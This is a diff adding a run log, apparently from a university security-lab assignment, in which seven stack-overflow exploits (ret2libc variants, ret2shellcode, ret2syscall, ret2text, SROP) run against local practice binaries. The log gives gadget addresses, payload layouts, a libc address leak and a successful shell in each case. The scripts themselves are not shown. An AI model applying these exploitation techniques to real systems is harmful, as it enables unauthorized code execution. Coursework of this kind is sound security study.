@@ -1,0 +1,80 @@
+================ exp_ret2libc1 ================
+[*] 目标 attachments/ret2libc1
+[*] 防护 arch=i386 NX=on PIE=False Canary=False RELRO=Partial
+[*] system@plt = 0x8048460，/bin/sh = 0x8048720
+[*] payload 124 字节：填充 | system@plt | 占位 | /bin/sh
+[x] Starting local process '/mnt/e/文档/作业/软件与系统安全2026秋/实验2/楼云韬_202628013229010_EX2A/楼云韬_202628013229010_ex2A_src/attachments/ret2libc1'
+[+] Starting local process '/mnt/e/文档/作业/软件与系统安全2026秋/实验2/楼云韬_202628013229010_EX2A/楼云韬_202628013229010_ex2A_src/attachments/ret2libc1': pid 455
+[*] Stopped process '/mnt/e/文档/作业/软件与系统安全2026秋/实验2/楼云韬_202628013229010_EX2A/楼云韬_202628013229010_ex2A_src/attachments/ret2libc1' (pid 455)
+[+] ret2libc1 利用成功，shell 中 id -un = venus，uid = 1000
+---- exp_ret2libc1 OK ----
+================ exp_ret2libc2 ================
+[*] 目标 attachments/ret2libc2
+[*] 防护 arch=i386 NX=on PIE=False Canary=False RELRO=Partial
+[*] Loaded 9 cached gadgets for '/mnt/e/文档/作业/软件与系统安全2026秋/实验2/楼云韬_202628013229010_EX2A/楼云韬_202628013229010_ex2A_src/attachments/ret2libc2'
+[*] gadget pop_ebx    pop ebx ; ret                0x804843d
+[*] gets@plt = 0x8048460，system@plt = 0x8048490，buf2 = 0x804a080
+[*] payload 136 字节，随后再送一行 "/bin/sh" 给 gets
+[x] Starting local process '/mnt/e/文档/作业/软件与系统安全2026秋/实验2/楼云韬_202628013229010_EX2A/楼云韬_202628013229010_ex2A_src/attachments/ret2libc2'
+[+] Starting local process '/mnt/e/文档/作业/软件与系统安全2026秋/实验2/楼云韬_202628013229010_EX2A/楼云韬_202628013229010_ex2A_src/attachments/ret2libc2': pid 469
+[*] Stopped process '/mnt/e/文档/作业/软件与系统安全2026秋/实验2/楼云韬_202628013229010_EX2A/楼云韬_202628013229010_ex2A_src/attachments/ret2libc2' (pid 469)
+[+] ret2libc2 利用成功，shell 中 id -un = venus，uid = 1000
+---- exp_ret2libc2 OK ----
+================ exp_ret2libc3 ================
+[*] 目标 attachments/ret2libc3
+[*] 防护 arch=i386 NX=on PIE=False Canary=False RELRO=Partial
+[*] 运行时 libc：/lib/i386-linux-gnu/libc.so.6
+[*] puts@plt = 0x8048460，main = 0x8048618，__libc_start_main@got = 0x804a024
+[x] Starting local process '/mnt/e/文档/作业/软件与系统安全2026秋/实验2/楼云韬_202628013229010_EX2A/楼云韬_202628013229010_ex2A_src/attachments/ret2libc3'
+[+] Starting local process '/mnt/e/文档/作业/软件与系统安全2026秋/实验2/楼云韬_202628013229010_EX2A/楼云韬_202628013229010_ex2A_src/attachments/ret2libc3': pid 480
+[*] 泄露 __libc_start_main = 0xf7d0dcf0 -> libc 基址 = 0xf7ce9000
+[*] system = 0xf7d39420，/bin/sh = 0xf7eacde8
+[*] Stopped process '/mnt/e/文档/作业/软件与系统安全2026秋/实验2/楼云韬_202628013229010_EX2A/楼云韬_202628013229010_ex2A_src/attachments/ret2libc3' (pid 480)
+[+] ret2libc3 利用成功，shell 中 id -un = venus，uid = 1000
+---- exp_ret2libc3 OK ----
+================ exp_ret2shellcode ================
+[*] 目标 attachments/ret2shellcode_rwx
+[*] 防护 arch=i386 NX=on PIE=False Canary=False RELRO=Partial
+[*] buf2 = 0x804a080，shellcode 44 字节
+[*] payload 116 字节：shellcode + 填充 + buf2 地址
+[x] Starting local process '/mnt/e/文档/作业/软件与系统安全2026秋/实验2/楼云韬_202628013229010_EX2A/楼云韬_202628013229010_ex2A_src/attachments/ret2shellcode_rwx'
+[+] Starting local process '/mnt/e/文档/作业/软件与系统安全2026秋/实验2/楼云韬_202628013229010_EX2A/楼云韬_202628013229010_ex2A_src/attachments/ret2shellcode_rwx': pid 493
+[*] Process '/mnt/e/文档/作业/软件与系统安全2026秋/实验2/楼云韬_202628013229010_EX2A/楼云韬_202628013229010_ex2A_src/attachments/ret2shellcode_rwx' stopped with exit code 0 (pid 493)
+[+] ret2shellcode 利用成功，shell 中 id -un = venus，uid = 1000
+---- exp_ret2shellcode OK ----
+================ exp_ret2syscall ================
+[*] 目标 attachments/ret2syscall
+[*] 防护 arch=i386 NX=on PIE=False Canary=False RELRO=Partial
+[*] Loaded 85 cached gadgets for '/mnt/e/文档/作业/软件与系统安全2026秋/实验2/楼云韬_202628013229010_EX2A/楼云韬_202628013229010_ex2A_src/attachments/ret2syscall'
+[*] gadget pop_eax    pop eax ; ret                0x80bb196
+[*] gadget pop_edx_ecx_ebx pop edx ; pop ecx ; pop ebx ; ret 0x806eb90
+[*] gadget int_0x80   int 0x80                     0x8049421
+[*] /bin/sh = 0x80be408
+[*] payload 140 字节，ROP 链 7 项
+[x] Starting local process '/mnt/e/文档/作业/软件与系统安全2026秋/实验2/楼云韬_202628013229010_EX2A/楼云韬_202628013229010_ex2A_src/attachments/ret2syscall'
+[+] Starting local process '/mnt/e/文档/作业/软件与系统安全2026秋/实验2/楼云韬_202628013229010_EX2A/楼云韬_202628013229010_ex2A_src/attachments/ret2syscall': pid 501
+[*] Process '/mnt/e/文档/作业/软件与系统安全2026秋/实验2/楼云韬_202628013229010_EX2A/楼云韬_202628013229010_ex2A_src/attachments/ret2syscall' stopped with exit code 0 (pid 501)
+[+] ret2syscall 利用成功，shell 中 id -un = venus，uid = 1000
+---- exp_ret2syscall OK ----
+================ exp_ret2text ================
+[*] 目标 attachments/ret2text
+[*] 防护 arch=i386 NX=on PIE=False Canary=False RELRO=Partial
+[*] secure = 0x80485fd，其中 mov [esp], 0x8048763 的指令在 0x804863a
+[*] payload 116 字节：0x6c+4 字节填充 + 返回地址
+[x] Starting local process '/mnt/e/文档/作业/软件与系统安全2026秋/实验2/楼云韬_202628013229010_EX2A/楼云韬_202628013229010_ex2A_src/attachments/ret2text'
+[+] Starting local process '/mnt/e/文档/作业/软件与系统安全2026秋/实验2/楼云韬_202628013229010_EX2A/楼云韬_202628013229010_ex2A_src/attachments/ret2text': pid 509
+[*] Process '/mnt/e/文档/作业/软件与系统安全2026秋/实验2/楼云韬_202628013229010_EX2A/楼云韬_202628013229010_ex2A_src/attachments/ret2text' stopped with exit code -11 (SIGSEGV) (pid 509)
+[+] ret2text 利用成功，shell 中 id -un = venus，uid = 1000
+---- exp_ret2text OK ----
+================ exp_srop ================
+[*] 目标 attachments/smallest
+[*] 防护 arch=amd64 NX=on PIE=False Canary=False RELRO=None
+[*] amd64 sigreturn frame = 304 字节
+[x] Starting local process '/mnt/e/文档/作业/软件与系统安全2026秋/实验2/楼云韬_202628013229010_EX2A/楼云韬_202628013229010_ex2A_src/attachments/smallest'
+[+] Starting local process '/mnt/e/文档/作业/软件与系统安全2026秋/实验2/楼云韬_202628013229010_EX2A/楼云韬_202628013229010_ex2A_src/attachments/smallest': pid 520
+[*] 泄露 1024 字节，栈指针 stack = 0x7ffccceea58a
+[*] 第二段 328 字节：execve(0x7ffccceea6ca = "/bin/sh")
+[*] Process '/mnt/e/文档/作业/软件与系统安全2026秋/实验2/楼云韬_202628013229010_EX2A/楼云韬_202628013229010_ex2A_src/attachments/smallest' stopped with exit code 0 (pid 520)
+[+] srop 利用成功，shell 中 id -un = venus，uid = 1000
+---- exp_srop OK ----
+全部案例结果：成功
